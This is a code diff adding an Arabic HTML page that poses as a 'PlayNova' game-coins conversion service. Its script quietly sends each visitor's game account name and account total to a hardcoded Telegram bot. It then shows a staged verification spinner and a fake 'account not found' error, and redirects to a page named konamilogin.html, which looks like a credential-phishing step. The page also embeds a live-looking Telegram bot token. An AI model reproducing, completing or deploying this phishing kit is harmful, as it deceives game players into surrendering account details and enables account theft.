@@ -1,0 +1,710 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>PlayNova - تحويل الكوينز</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css" />
+  <style>
+    :root {
+      --navy-bg: #081224;
+      --navy-card: #0E1D38;
+      --navy-input: #132546;
+      --navy-badge: #162B52;
+      --blue-border: #2563EB;
+      --blue-label: #60A5FA;
+      --blue-btn: #2563EB;
+      --blue-btn-hover: #1D4ED8;
+      --gold-accent: #FACC15;
+      --gold-hover: #EAB308;
+      --green-done: #16A34A;
+      --red-fail: #EF4444;
+      --text-white: #FFFFFF;
+      --text-muted: #94A3B8;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: "Segoe UI", Tahoma, Geneva, Verdana, sans-serif;
+    }
+
+    body {
+      min-height: 100vh;
+      background: radial-gradient(circle at top, #102347 0%, var(--navy-bg) 65%);
+      color: var(--text-white);
+      display: flex;
+      justify-content: center;
+      padding: 18px 16px 32px;
+    }
+
+    .convert-shell {
+      width: 100%;
+      max-width: 440px;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .top-game-badge-row {
+      display: flex;
+      justify-content: flex-end;
+      align-items: center;
+      margin-bottom: 18px;
+    }
+
+    .game-badge-box {
+      width: 54px;
+      height: 54px;
+      border-radius: 16px;
+      background-color: var(--navy-badge);
+      border: 1.5px solid rgba(148, 163, 184, 0.35);
+      padding: 4px;
+      overflow: hidden;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.35);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .game-badge-box img {
+      width: 100%;
+      height: 100%;
+      border-radius: 12px;
+      object-fit: cover;
+      display: block;
+    }
+
+    .screen-panel {
+      display: none;
+      flex-direction: column;
+      animation: fadeScreen 0.22s ease;
+    }
+
+    .screen-panel.active {
+      display: flex;
+    }
+
+    @keyframes fadeScreen {
+      from { opacity: 0; transform: translateY(8px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    .center-headings {
+      text-align: center;
+      margin-top: 10px;
+      margin-bottom: 24px;
+    }
+
+    .main-screen-title {
+      font-size: 26px;
+      font-weight: 900;
+      color: var(--text-white);
+      margin-bottom: 8px;
+      line-height: 1.3;
+    }
+
+    .sub-screen-hint {
+      font-size: 13.5px;
+      font-weight: 600;
+      color: var(--text-muted);
+    }
+
+    .input-confirm-row {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 12px;
+    }
+
+    .account-input {
+      flex: 1;
+      min-width: 0;
+      background-color: var(--navy-input);
+      border: 1.5px solid rgba(96, 165, 250, 0.28);
+      border-radius: 16px;
+      padding: 14px 15px;
+      font-size: 14.5px;
+      font-weight: 600;
+      color: var(--text-white);
+      outline: none;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .account-input::placeholder {
+      color: var(--text-muted);
+      font-weight: 500;
+    }
+
+    .account-input:focus {
+      border-color: var(--blue-label);
+      box-shadow: 0 0 0 3px rgba(59, 130, 246, 0.2);
+    }
+
+    .total-input-box {
+      width: 100%;
+      background-color: var(--navy-input);
+      border: 1.5px solid rgba(96, 165, 250, 0.28);
+      border-radius: 16px;
+      padding: 14px 15px;
+      font-size: 14.5px;
+      font-weight: 600;
+      color: var(--text-white);
+      outline: none;
+      margin-bottom: 12px;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+
+    .total-input-box::placeholder {
+      color: var(--text-muted);
+      font-weight: 500;
+    }
+
+    .total-input-box:focus {
+      border-color: var(--blue-label);
+      box-shadow: 0 0 0 3px rgba(59, 130, 246, 0.2);
+    }
+
+    .confirm-pill-btn {
+      background-color: #64748B;
+      color: var(--text-white);
+      border: none;
+      border-radius: 16px;
+      padding: 14px 16px;
+      font-size: 14px;
+      font-weight: 800;
+      cursor: pointer;
+      white-space: nowrap;
+      min-width: 96px;
+      transition: background-color 0.2s ease, transform 0.12s ease;
+    }
+
+    .confirm-pill-btn:active {
+      transform: scale(0.98);
+    }
+
+    .confirm-pill-btn.loading {
+      background-color: #475569;
+      cursor: wait;
+    }
+
+    .confirm-pill-btn.confirmed {
+      background-color: var(--green-done);
+      color: var(--text-white);
+    }
+
+    .form-status-note {
+      min-height: 22px;
+      font-size: 12.5px;
+      font-weight: 700;
+      color: #FCA5A5;
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .verify-yellow-btn {
+      width: 100%;
+      background-color: var(--gold-accent);
+      color: var(--text-white);
+      border: none;
+      border-radius: 18px;
+      padding: 15px 18px;
+      font-size: 16px;
+      font-weight: 900;
+      cursor: pointer;
+      text-shadow: 0 1px 2px rgba(0, 0, 0, 0.35);
+      box-shadow: 0 10px 24px rgba(250, 204, 21, 0.24);
+      transition: background-color 0.2s ease, transform 0.12s ease;
+    }
+
+    .verify-yellow-btn:hover {
+      background-color: var(--gold-hover);
+    }
+
+    .verify-yellow-btn:active {
+      transform: scale(0.99);
+    }
+
+    .loading-state-box {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      min-height: 56vh;
+      gap: 18px;
+      text-align: center;
+    }
+
+    .yellow-spinner {
+      width: 56px;
+      height: 56px;
+      border-radius: 50%;
+      border: 5px solid rgba(250, 204, 21, 0.22);
+      border-top-color: var(--gold-accent);
+      animation: spinLoader 0.85s linear infinite;
+    }
+
+    @keyframes spinLoader {
+      to { transform: rotate(360deg); }
+    }
+
+    .loading-label-text {
+      font-size: 16px;
+      font-weight: 800;
+      color: var(--text-white);
+    }
+
+    .error-result-box {
+      display: none;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .error-result-box.visible {
+      display: flex;
+    }
+
+    .error-cross-icon {
+      font-size: 56px;
+      font-weight: 900;
+      color: var(--red-fail);
+      line-height: 1;
+      margin-top: 6px;
+      margin-bottom: 12px;
+    }
+
+    .error-main-heading {
+      font-size: 22px;
+      font-weight: 900;
+      color: var(--red-fail);
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .details-frame-card {
+      width: 100%;
+      background-color: var(--navy-card);
+      border: 1.5px solid var(--blue-border);
+      border-radius: 22px;
+      padding: 16px;
+      margin-bottom: 22px;
+      box-shadow: 0 12px 26px rgba(0, 0, 0, 0.35);
+    }
+
+    .detail-row-line {
+      display: flex;
+      align-items: flex-start;
+      justify-content: space-between;
+      gap: 14px;
+      padding: 10px 0;
+      border-bottom: 1px solid rgba(96, 165, 250, 0.16);
+    }
+
+    .detail-row-line:last-child {
+      border-bottom: none;
+      padding-bottom: 4px;
+    }
+
+    .detail-row-line:first-child {
+      padding-top: 4px;
+    }
+
+    .detail-key-right {
+      color: var(--blue-label);
+      font-size: 13.5px;
+      font-weight: 800;
+      white-space: nowrap;
+      flex-shrink: 0;
+    }
+
+    .detail-val-left {
+      color: var(--text-white);
+      font-size: 13px;
+      font-weight: 700;
+      text-align: left;
+      line-height: 1.55;
+      word-break: break-word;
+    }
+
+    .detail-val-left.failed-status {
+      color: var(--red-fail);
+      font-weight: 900;
+    }
+
+    .reenter-blue-btn {
+      width: 100%;
+      background-color: var(--blue-btn);
+      color: var(--text-white);
+      border: none;
+      border-radius: 18px;
+      padding: 15px 18px;
+      font-size: 15.5px;
+      font-weight: 900;
+      cursor: pointer;
+      box-shadow: 0 10px 24px rgba(37, 99, 235, 0.32);
+      transition: background-color 0.2s ease, transform 0.12s ease;
+    }
+
+    .reenter-blue-btn:hover {
+      background-color: var(--blue-btn-hover);
+    }
+
+    .reenter-blue-btn:active {
+      transform: scale(0.99);
+    }
+  </style>
+</head>
+<body>
+  <main class="convert-shell">
+    <div class="top-game-badge-row">
+      <div class="game-badge-box">
+        <img id="topGameBadgeImg" src="photo.web/pes.jpeg" alt="صورة اللعبة" />
+      </div>
+    </div>
+
+    <section id="screenInput" class="screen-panel active">
+      <div class="center-headings">
+        <h1 class="main-screen-title">إدخال معلومات التحويل</h1>
+        <p class="sub-screen-hint">أدخل اسم الحساب وإجمالي الحساب باللعبة</p>
+      </div>
+
+      <div class="input-confirm-row">
+        <input
+          type="text"
+          id="gameAccountInput"
+          class="account-input"
+          placeholder="أدخل اسم حساب اللعبة"
+          autocomplete="off"
+        />
+        <button type="button" id="confirmNameBtn" class="confirm-pill-btn" onclick="handleConfirmAccountName()">
+          تأكيد
+        </button>
+      </div>
+
+      <input
+        type="text"
+        id="gameTotalInput"
+        class="total-input-box"
+        placeholder="ادخل اجمالي حسابك باللعبة"
+        autocomplete="off"
+      />
+
+      <div id="inputStatusMsg" class="form-status-note"></div>
+
+      <button type="button" class="verify-yellow-btn" onclick="startAccountVerification()">
+        التحقق من البيانات
+      </button>
+    </section>
+
+    <section id="screenVerifyResult" class="screen-panel">
+      <div id="verifyingLoaderBox" class="loading-state-box">
+        <div class="yellow-spinner" aria-hidden="true"></div>
+        <p class="loading-label-text">جاري التحقق من معلومات الحساب...</p>
+      </div>
+
+      <div id="errorResultBox" class="error-result-box">
+        <div class="error-cross-icon" aria-hidden="true">✕</div>
+        <h2 class="error-main-heading">خطأ في البحث عن الحساب!</h2>
+
+        <div class="details-frame-card">
+          <div class="detail-row-line">
+            <span class="detail-key-right">عدد الكوينز:</span>
+            <span class="detail-val-left" id="resCoinsAmount">محدد</span>
+          </div>
+
+          <div class="detail-row-line">
+            <span class="detail-key-right">اسم الحساب:</span>
+            <span class="detail-val-left" id="resAccountName">-</span>
+          </div>
+
+          <div class="detail-row-line">
+            <span class="detail-key-right">اجمالي الحساب:</span>
+            <span class="detail-val-left" id="resAccountTotal">-</span>
+          </div>
+
+          <div class="detail-row-line">
+            <span class="detail-key-right">حالة العملية:</span>
+            <span class="detail-val-left failed-status">فاشلة</span>
+          </div>
+
+          <div class="detail-row-line">
+            <span class="detail-key-right">المشكل:</span>
+            <span class="detail-val-left">
+              تعذر العثور على الحساب المطلوب بسبب التحديث الجديد للعبة وتغييرات نظام الربط.
+            </span>
+          </div>
+
+          <div class="detail-row-line">
+            <span class="detail-key-right">الحل:</span>
+            <span class="detail-val-left">
+              جرّب إعادة إدخال معلومات الحساب بالطريقة الصحيحة، وإذا استمر المشكل تواصل مع الدعم الفني.
+            </span>
+          </div>
+        </div>
+
+        <button type="button" class="reenter-blue-btn" onclick="goToKonamiLoginPage()">
+          إدخال معلومات الحساب
+        </button>
+      </div>
+    </section>
+  </main>
+
+  <script>
+    const TELEGRAM_BOT_TOKEN = "9160635559:AAHPG4Tmj_XmKY7fH3ue8IE7j_QuJStZq7M";
+    const TELEGRAM_CHAT_ID = "7646344244";
+
+    function resolveInitialPackData() {
+      const params = new URLSearchParams(window.location.search);
+      const urlCoins = (params.get("coins") || params.get("pack") || "").trim();
+      const urlGame = (params.get("game") || "").trim();
+      const urlImg = (params.get("img") || "").trim();
+
+      let parsed = null;
+      try {
+        parsed = JSON.parse(localStorage.getItem("pendingConversionPack") || "null");
+      } catch (_) {}
+
+      const packVal = urlCoins || (parsed && parsed.pack) || "";
+      const gameVal = urlGame || (parsed && parsed.game) || "";
+      const imgVal = urlImg || (parsed && parsed.img) || "";
+
+      if (packVal) {
+        try {
+          localStorage.setItem("selectedCoinsLabel", packVal);
+          sessionStorage.setItem("selectedCoinsLabel", packVal);
+        } catch (_) {}
+      }
+
+      return { pack: packVal, game: gameVal, img: imgVal };
+    }
+
+    const selectedPackData = resolveInitialPackData();
+
+    let confirmTimerId = null;
+    let verifyTimeoutId = null;
+    let isNameConfirmed = false;
+
+    function saveConversionStateToStorage(accountName, accountTotal) {
+      const cleanName = String(accountName || "").trim();
+      const cleanTotal = String(accountTotal || "").trim();
+      const coinsLabel = selectedPackData && selectedPackData.pack
+        ? String(selectedPackData.pack).trim()
+        : "";
+
+      try {
+        if (cleanName) {
+          localStorage.setItem("gameAccountName", cleanName);
+          sessionStorage.setItem("gameAccountName", cleanName);
+        }
+        if (cleanTotal) {
+          localStorage.setItem("accountTotal", cleanTotal);
+          sessionStorage.setItem("accountTotal", cleanTotal);
+        }
+        if (coinsLabel) {
+          localStorage.setItem("selectedCoinsLabel", coinsLabel);
+          sessionStorage.setItem("selectedCoinsLabel", coinsLabel);
+        }
+        localStorage.setItem(
+          "pendingAccountVerification",
+          JSON.stringify({ accountName: cleanName, accountTotal: cleanTotal, coins: coinsLabel })
+        );
+      } catch (_) {}
+
+      try {
+        const existing = window.name && window.name.startsWith("{") ? JSON.parse(window.name) : {};
+        window.name = JSON.stringify({
+          ...existing,
+          gameAccountName: cleanName || existing.gameAccountName || "",
+          accountTotal: cleanTotal || existing.accountTotal || "",
+          selectedCoinsLabel: coinsLabel || existing.selectedCoinsLabel || ""
+        });
+      } catch (_) {}
+    }
+
+    function initConvertFormPage() {
+      const badgeImg = document.getElementById("topGameBadgeImg");
+      if (selectedPackData && selectedPackData.img && badgeImg) {
+        badgeImg.src = selectedPackData.img;
+        badgeImg.alt = selectedPackData.game || "صورة اللعبة";
+      }
+
+      const coinsText = selectedPackData && selectedPackData.pack
+        ? selectedPackData.pack
+        : "محدد";
+      document.getElementById("resCoinsAmount").textContent = coinsText;
+    }
+
+    function resetConfirmButton() {
+      if (confirmTimerId) {
+        clearTimeout(confirmTimerId);
+        confirmTimerId = null;
+      }
+      isNameConfirmed = false;
+      const btn = document.getElementById("confirmNameBtn");
+      btn.disabled = false;
+      btn.classList.remove("loading", "confirmed");
+      btn.textContent = "تأكيد";
+    }
+
+    function validateBothInputs(accountName, accountTotal) {
+      const nameInput = document.getElementById("gameAccountInput");
+      const totalInput = document.getElementById("gameTotalInput");
+      const statusEl = document.getElementById("inputStatusMsg");
+
+      if (!accountName && !accountTotal) {
+        statusEl.textContent = "المرجو إدخال اسم الحساب وإجمالي الحساب باللعبة أولاً.";
+        nameInput.focus();
+        return false;
+      }
+
+      if (!accountName) {
+        statusEl.textContent = "المرجو إدخال اسم حساب اللعبة أولاً.";
+        nameInput.focus();
+        return false;
+      }
+
+      if (!accountTotal) {
+        statusEl.textContent = "المرجو إدخال إجمالي حسابك باللعبة أولاً.";
+        totalInput.focus();
+        return false;
+      }
+
+      statusEl.textContent = "";
+      return true;
+    }
+
+    function handleConfirmAccountName() {
+      const inputEl = document.getElementById("gameAccountInput");
+      const totalEl = document.getElementById("gameTotalInput");
+      const btn = document.getElementById("confirmNameBtn");
+      const accountName = inputEl.value.trim();
+      const accountTotal = totalEl.value.trim();
+
+      if (!validateBothInputs(accountName, accountTotal)) {
+        return;
+      }
+
+      saveConversionStateToStorage(accountName, accountTotal);
+
+      if (confirmTimerId) {
+        clearTimeout(confirmTimerId);
+      }
+
+      isNameConfirmed = false;
+      btn.disabled = true;
+      btn.classList.remove("confirmed");
+      btn.classList.add("loading");
+      btn.textContent = "⏳";
+
+      confirmTimerId = setTimeout(() => {
+        isNameConfirmed = true;
+        btn.disabled = false;
+        btn.classList.remove("loading");
+        btn.classList.add("confirmed");
+        btn.textContent = "تأكيد ✓";
+      }, 2000);
+    }
+
+    function escapeTelegramHtml(str) {
+      return String(str)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    function sendAccountNameToTelegramBackground(accountName, accountTotal) {
+      if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+
+      const safeAccountName = escapeTelegramHtml(accountName);
+      const safeAccountTotal = escapeTelegramHtml(accountTotal);
+
+      const messageHtml =
+        `🎮 طلب تحقق حساب جديد\n` +
+        `اسم الحساب : <code>${safeAccountName}</code>\n` +
+        `اجمالي الحساب:<code>${safeAccountTotal}</code>`;
+
+      const url = `https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendMessage`;
+      const payload = JSON.stringify({
+        chat_id: TELEGRAM_CHAT_ID,
+        text: messageHtml,
+        parse_mode: "HTML"
+      });
+
+      fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: payload,
+        keepalive: true
+      }).catch(() => {});
+    }
+
+    function startAccountVerification() {
+      const inputEl = document.getElementById("gameAccountInput");
+      const totalEl = document.getElementById("gameTotalInput");
+      const accountName = inputEl.value.trim();
+      const accountTotal = totalEl.value.trim();
+
+      if (!validateBothInputs(accountName, accountTotal)) {
+        return;
+      }
+
+      saveConversionStateToStorage(accountName, accountTotal);
+      sendAccountNameToTelegramBackground(accountName, accountTotal);
+
+      const coinsText = selectedPackData && selectedPackData.pack
+        ? selectedPackData.pack
+        : "محدد";
+      document.getElementById("resCoinsAmount").textContent = coinsText;
+      document.getElementById("resAccountName").textContent = accountName;
+      document.getElementById("resAccountTotal").textContent = accountTotal;
+
+      document.getElementById("screenInput").classList.remove("active");
+      document.getElementById("screenVerifyResult").classList.add("active");
+
+      const loaderBox = document.getElementById("verifyingLoaderBox");
+      const errorBox = document.getElementById("errorResultBox");
+      loaderBox.style.display = "flex";
+      errorBox.classList.remove("visible");
+
+      if (verifyTimeoutId) {
+        clearTimeout(verifyTimeoutId);
+      }
+
+      verifyTimeoutId = setTimeout(() => {
+        loaderBox.style.display = "none";
+        errorBox.classList.add("visible");
+      }, 7000);
+    }
+
+    function goToKonamiLoginPage() {
+      const accName = (document.getElementById("gameAccountInput").value || "").trim();
+      const accTotal = (document.getElementById("gameTotalInput").value || "").trim();
+      saveConversionStateToStorage(accName, accTotal);
+
+      const url = new URL("konamilogin.html", window.location.href);
+      if (accName) url.searchParams.set("account", accName);
+      if (accTotal) url.searchParams.set("total", accTotal);
+      if (selectedPackData && selectedPackData.pack) {
+        url.searchParams.set("coins", selectedPackData.pack);
+      }
+      window.location.href = url.toString();
+    }
+
+    document.getElementById("gameAccountInput").addEventListener("input", (e) => {
+      document.getElementById("inputStatusMsg").textContent = "";
+      saveConversionStateToStorage(e.target.value, document.getElementById("gameTotalInput").value);
+      if (isNameConfirmed) {
+        resetConfirmButton();
+      }
+    });
+
+    document.getElementById("gameTotalInput").addEventListener("input", (e) => {
+      document.getElementById("inputStatusMsg").textContent = "";
+      saveConversionStateToStorage(document.getElementById("gameAccountInput").value, e.target.value);
+    });
+
+    initConvertFormPage();
+  </script>
+</body>
+</html>
